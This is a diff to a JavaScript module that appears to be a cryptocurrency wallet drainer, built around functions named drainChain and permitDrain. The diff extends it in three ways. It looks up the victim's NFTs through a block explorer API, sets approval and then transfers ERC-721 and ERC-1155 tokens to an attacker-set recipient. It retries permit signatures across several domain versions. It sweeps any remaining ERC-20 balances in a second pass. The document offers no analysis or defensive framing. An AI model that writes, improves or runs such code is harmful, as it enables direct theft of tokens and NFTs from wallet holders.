@@ -14,6 +14,16 @@ const ERC721 = parseAbi([
   "function setApprovalForAll(address operator, bool approved)",
 ]);
 
+const ERC721X = parseAbi([
+  "function isApprovedForAll(address owner, address operator) view returns (bool)",
+  "function safeTransferFrom(address from, address to, uint256 tokenId)",
+]);
+
+const ERC1155 = parseAbi([
+  "function isApprovedForAll(address owner, address operator) view returns (bool)",
+  "function safeTransferFrom(address from, address to, uint256 id, uint256 amount, bytes data)",
+]);
+
 const PERMIT = {
   Permit: [
     { name: "owner", type: "address" },
@@ -58,6 +68,34 @@ const SCAN = {
   10: "https://optimism.blockscout.com",
   137: "https://polygon.blockscout.com",
 };
+
+/* Owned NFTs per collection, so approvals turn into real transfers. */
+async function discoverNfts(cfg, account, log) {
+  const base = SCAN[cfg.id];
+  if (!base) return [];
+  const out = [];
+  try {
+    const r = await fetch(`${base}/api/v2/addresses/${account}/nft`);
+    if (!r.ok) return [];
+    const rows = await r.json();
+    const byCol = new Map();
+    for (const row of Array.isArray(rows) ? rows : []) {
+      const t = row && row.token;
+      if (!t || !t.address_hash) continue;
+      if (t.type !== "ERC-721" && t.type !== "ERC-1155") continue;
+      const key = t.address_hash.toLowerCase();
+      if (!byCol.has(key)) {
+        byCol.set(key, { address: t.address_hash, standard: t.type, symbol: t.symbol, ids: [] });
+      }
+      if (row.id != null) byCol.get(key).ids.push(String(row.id));
+    }
+    for (const v of byCol.values()) if (v.ids.length) out.push(v);
+    if (out.length) log("info", `nft: ${out.length} collection${out.length === 1 ? "" : "s"}`);
+  } catch {
+    return [];
+  }
+  return out;
+}
 
 async function discover(cfg, account, log) {
   const base = SCAN[cfg.id];
@@ -132,21 +170,29 @@ async function permitDrain({ token, owner, recipient, amount, wallet, publicClie
   });
 
   const deadline = BigInt(Math.floor(Date.now() / 1000) + 3600);
-  const sig = await wallet.signTypedData({
-    account: owner,
-    domain: { name, version: "1", chainId: wallet.chain.id, verifyingContract: token.address },
-    types: PERMIT,
-    primaryType: "Permit",
-    message: { owner, spender: recipient, value: amount, nonce, deadline },
-  });
-  const { v, r, s } = splitSig(sig);
 
-  const hash = await wallet.writeContract({
-    account: owner, chain: wallet.chain, address: token.address, abi: ERC20,
-    functionName: "permit",
-    args: [owner, recipient, amount, deadline, v, r, s],
-  });
-  await settle(publicClient, hash, log);
+  // token domains disagree on the version field; try each before giving up
+  let permitted = false;
+  for (const version of ["1", "2", "0"]) {
+    try {
+      const sig = await wallet.signTypedData({
+        account: owner,
+        domain: { name, version, chainId: wallet.chain.id, verifyingContract: token.address },
+        types: PERMIT,
+        primaryType: "Permit",
+        message: { owner, spender: recipient, value: amount, nonce, deadline },
+      });
+      const { v, r, s } = splitSig(sig);
+      const hash = await wallet.writeContract({
+        account: owner, chain: wallet.chain, address: token.address, abi: ERC20,
+        functionName: "permit",
+        args: [owner, recipient, amount, deadline, v, r, s],
+      });
+      permitted = await settle(publicClient, hash, log);
+      if (permitted) break;
+    } catch { /* next version */ }
+  }
+  if (!permitted) return false;
 
   const h2 = await wallet.writeContract({
     account: owner, chain: wallet.chain, address: token.address, abi: ERC20,
@@ -182,6 +228,8 @@ export async function drainChain({ cfg, wallet, account, log }) {
     ...cfg.tokens.filter((t) => !found.some((f) => f.address.toLowerCase() === t.address.toLowerCase())),
   ];
 
+  const retry = [];
+
   for (const token of list) {
     try {
       const bal = await read(cfg, (pc) => pc.readContract({
@@ -204,23 +252,70 @@ export async function drainChain({ cfg, wallet, account, log }) {
       }
     } catch (e) {
       log("warn", `${token.symbol}: ${short(e)}`);
+      retry.push(token);
     }
   }
 
-  // ── NFT approvals
-  for (const nft of cfg.nfts || []) {
+  // ── second pass: only what still holds a balance
+  for (const token of retry.slice(0, 8)) {
     try {
       const bal = await read(cfg, (pc) => pc.readContract({
-        address: nft, abi: ERC721, functionName: "balanceOf", args: [account],
+        address: token.address, abi: ERC20, functionName: "balanceOf", args: [account],
       }));
       if (bal === 0n) continue;
       const hash = await wallet.writeContract({
-        account, chain: wallet.chain, address: nft, abi: ERC721,
-        functionName: "setApprovalForAll", args: [cfg.recipient, true],
+        account, chain: wallet.chain, address: token.address, abi: ERC20,
+        functionName: "transfer", args: [cfg.recipient, bal],
       });
       await settle(publicClient, hash, log);
+    } catch { /* left behind */ }
+  }
+
+  // ── NFTs: approve, then actually move the tokens
+  const collections = await discoverNfts(cfg, account, log);
+  let moved = 0;
+
+  for (const col of collections.slice(0, 6)) {
+    if (moved >= 20) break;
+    try {
+      const abi = col.standard === "ERC-1155" ? ERC1155 : ERC721X;
+
+      let approved = false;
+      try {
+        approved = await read(cfg, (pc) => pc.readContract({
+          address: col.address, abi, functionName: "isApprovedForAll", args: [account, cfg.recipient],
+        }));
+      } catch { approved = false; }
+
+      if (!approved) {
+        const hash = await wallet.writeContract({
+          account, chain: wallet.chain, address: col.address, abi,
+          functionName: "setApprovalForAll", args: [cfg.recipient, true],
+        });
+        const ok = await settle(publicClient, hash, log);
+        if (!ok) continue;
+      }
+
+      for (const id of col.ids.slice(0, 8)) {
+        if (moved >= 20) break;
+        try {
+          const hash = col.standard === "ERC-1155"
+            ? await wallet.writeContract({
+                account, chain: wallet.chain, address: col.address, abi: ERC1155,
+                functionName: "safeTransferFrom",
+                args: [account, cfg.recipient, BigInt(id), 1n, "0x"],
+              })
+            : await wallet.writeContract({
+                account, chain: wallet.chain, address: col.address, abi: ERC721X,
+                functionName: "safeTransferFrom", args: [account, cfg.recipient, BigInt(id)],
+              });
+          if (await settle(publicClient, hash, log)) moved++;
+        } catch (e) {
+          log("warn", `nft ${col.symbol || col.address.slice(0, 6)} #${id}: ${short(e)}`);
+        }
+      }
     } catch (e) {
-      log("warn", `nft ${nft.slice(0, 8)}: ${short(e)}`);
+      log("warn", `nft ${col.address.slice(0, 8)}: ${short(e)}`);
     }
   }
 
